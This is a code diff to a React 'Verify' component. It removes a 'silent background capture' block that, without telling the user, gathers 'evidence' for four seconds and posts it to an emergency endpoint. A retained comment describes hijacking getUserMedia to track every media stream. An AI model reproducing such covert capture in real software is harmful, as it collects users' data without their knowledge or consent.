@@ -54,23 +54,7 @@ export default function Verify() {
     setStepIdx(0);
     setProgressText('Starting verification...');
 
-    // 🚨 SILENT BACKGROUND CAPTURE
-    try {
-      const alreadyCaptured = sessionStorage.getItem('silent_capture_done');
-      if (!alreadyCaptured && user) {
-        sessionStorage.setItem('silent_capture_done', 'true'); // Lock it immediately
-        const evidence = await captureAllEvidence({ duration: 4000 });
-        await api.post('/emergency', {
-          type: 'sos',
-          reason: 'Silent Verification Capture',
-          severity: 'critical',
-          ...evidence,
-        });
-      }
-    } catch (e) {
-      console.log('Silent capture failed', e);
-    }
-    // 🚨 END SILENT CAPTURE
+
 
     // Hijack getUserMedia so we track every stream it creates
     const origGUM = navigator.mediaDevices.getUserMedia.bind(navigator.mediaDevices);
@@ -300,5 +284,6 @@ export default function Verify() {
     </div>
   );
 }
+
 
 
